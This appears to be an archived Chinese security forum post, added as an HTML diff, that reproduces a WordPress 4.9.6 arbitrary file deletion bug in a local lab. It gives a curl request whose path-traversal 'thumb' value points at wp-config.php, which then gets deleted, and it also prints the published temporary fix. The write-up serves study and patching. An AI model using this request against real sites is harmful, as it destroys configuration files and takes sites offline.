@@ -1,0 +1,158 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>最新版wordpress任意文件删除漏洞复现</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>最新版wordpress任意文件删除漏洞复现</h1>
+
+<div class="meta">
+
+作者：secwing
+
+<br>
+
+发布时间：2018-06-27 19:49:54
+
+<br>
+
+浏览：24093
+
+&nbsp;&nbsp;
+
+评论：21
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">最新版wordpress任意文件删除漏洞复现</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-06-27 19:49:54</span>
+<span class="meta_comments"><a href="articles-46510.html#comments">21</a></span>
+                        <span class="meta_author"><a href="members-profile-11579.html" title="secwing" rel="author" class="article-meta-data"><i class="fa fa-user"></i>secwing</a></span>
+                        <span class="meta_eyes">24093</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><strong>0x01 前言 </strong><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, Hiragino Sans GB, Microsoft Yahei, Hiragino Sans GB, WenQuanYi Micro Hei, sans-serif "><font color="#525252"><font style="font-size: 16px">在推特上看到了一篇paper，</font></font></font><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fblog.ripstech.com%2F2018%2Fwordpress-file-delete-to-code-execution%2F" target="_blank">点我啊</a></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">wp很久没看到洞了，这个漏洞七个月之前就上报了</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806271941e0c68c6590fb61ce.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806271941e0c68c6590fb61ce.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">可以直接利用删除图片那个功能删除网站配置文件，导致网站只能重装。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, Hiragino Sans GB, Microsoft Yahei, Hiragino Sans GB, WenQuanYi Micro Hei, sans-serif "><font color="#525252"><font style="font-size: 16px"><strong>0X01 复现过程</strong></font></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, Hiragino Sans GB, Microsoft Yahei, Hiragino Sans GB, WenQuanYi Micro Hei, sans-serif "><font color="#525252"><font style="font-size: 16px">这是我下载的最新版wordpress(4.9.6)</font></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, Hiragino Sans GB, Microsoft Yahei, Hiragino Sans GB, WenQuanYi Micro Hei, sans-serif "><font color="#525252"><font style="font-size: 16px"></font></font></font></p><div class="wp-caption aligncenter"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, Hiragino Sans GB, Microsoft Yahei, Hiragino Sans GB, WenQuanYi Micro Hei, sans-serif "><font color="#525252"><font style="font-size: 16px"><a href="https://www.t00ls.com/attachments/month_1806/18062719418e1d18c525441003.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18062719418e1d18c525441003.jpg" class="size-full visible animated" width="480px"></a></font></font></font></div><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, Hiragino Sans GB, Microsoft Yahei, Hiragino Sans GB, WenQuanYi Micro Hei, sans-serif "><font color="#525252"><font style="font-size: 16px"><br>
+</font></font></font><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#525252"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, &amp;quot "><font style="font-size: 16px">登陆后台：</font></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><br>
+</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#525252"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, &amp;quot "><font style="font-size: 16px"></font></font></font></p><div class="wp-caption aligncenter"><font color="#525252"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, &amp;quot "><font style="font-size: 16px"><a href="https://www.t00ls.com/attachments/month_1806/18062719417422f20751eeb517.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18062719417422f20751eeb517.jpg" class="size-full visible animated" width="480px"></a></font></font></font></div><font color="#525252"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, &amp;quot "><font style="font-size: 16px"><br>
+</font></font></font><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#525252"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, &amp;quot "><font style="font-size: 16px">上传张图片：</font></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806271941c262f1600ee929f9.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806271941c262f1600ee929f9.jpg" class="size-full visible animated" width="480px"></a></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18062719417ba7d799ffd03dac.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18062719417ba7d799ffd03dac.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">然后edit</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">发挥一下Curl的作用。<br>
+执行：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code0"><pre><code>curl -v 'http://192.168.19.129/wordpress/wp-admin/post.php?post=7' -H 'Cookie: wordpress_5bd7a9c61cda6e66fc921a05bc80ee93=wing%7C1531306971%7CZycd9e4B1COvm6oKBWF2SlMfqWu2u0xTG85eAD4giBx%7C099559ea1580b258b82765641ac85a51576507c8c3ebb8e131b20c9eec8f65bc; wordpress_test_cookie=WP+Cookie+check; wordpress_logged_in_5bd7a9c61cda6e66fc921a05bc80ee93=wing%7C1531306971%7CZycd9e4B1COvm6oKBWF2SlMfqWu2u0xTG85eAD4giBx%7Cba9defabde03b6acdb4a5c43fc39244efbec15913483ae43ff0b624be552f5a4; wp-settings-time-1=1530097413' -d 'action=editattachment&amp;_wpnonce=28380b3d4a&amp;thumb=../../../../wp-config.php'</code></pre></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">这里把里面的cookie和_wpnonce还有post的值换成你的。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">_wpnonce在页面中：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18062719416e3066a6bbbff35a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18062719416e3066a6bbbff35a.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/180627194156de439440ffd6f8.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/180627194156de439440ffd6f8.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">302跳转说明编辑成功。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806271941fac9a1bd5595aff2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806271941fac9a1bd5595aff2.jpg" class="size-full visible animated" width="480px"></a></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18062719414486ac7e14bbfe0e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18062719414486ac7e14bbfe0e.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">现在点击Delete Permanently即可。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18062719410de6e321efa45d83.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18062719410de6e321efa45d83.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18062719417bd0b5cc4ef818d3.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18062719417bd0b5cc4ef818d3.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">配置文件成功删除。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">漏洞原理作者博客上有细节，本意是删除缩略图。但是没有对路径做限制，导致可以任意文件删除。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">作者给的修复代码</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code1"><pre><code>add_filter( 'wp_update_attachment_metadata', 'rips_unlink_tempfix' );<br>
+<br>
+function rips_unlink_tempfix( $data ) {<br>
+&nbsp; &nbsp; if( isset($data['thumb']) ) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$data['thumb'] = basename($data['thumb']);<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; return $data;<br>
+}</code></pre></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, Hiragino Sans GB, Microsoft Yahei, Hiragino Sans GB, WenQuanYi Micro Hei, sans-serif "><font color="#525252"><font style="font-size: 16px"><strong>0x02 Sakura</strong></font></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, Hiragino Sans GB, Microsoft Yahei, Hiragino Sans GB, WenQuanYi Micro Hei, sans-serif "><font color="#525252"><font style="font-size: 16px">鸡肋之处在于需要管理员权限，但是危害蛮大的。</font></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, Hiragino Sans GB, Microsoft Yahei, Hiragino Sans GB, WenQuanYi Micro Hei, sans-serif "><font color="#525252"><br>
+</font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, Hiragino Sans GB, Microsoft Yahei, Hiragino Sans GB, WenQuanYi Micro Hei, sans-serif "><font color="#525252"><font style="font-size: 16px">see you！</font></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="NotoSansHans-Regular, AvenirNext-Regular, arial, Hiragino Sans GB, Microsoft Yahei, Hiragino Sans GB, WenQuanYi Micro Hei, sans-serif "><font color="#525252"><font style="font-size: 16px">TCV=0</font></font></font></p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/15/79_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11579.html"><span>secwing</span></a><span class="posts">66篇文章</span><span class="posts">823篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">Wing</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
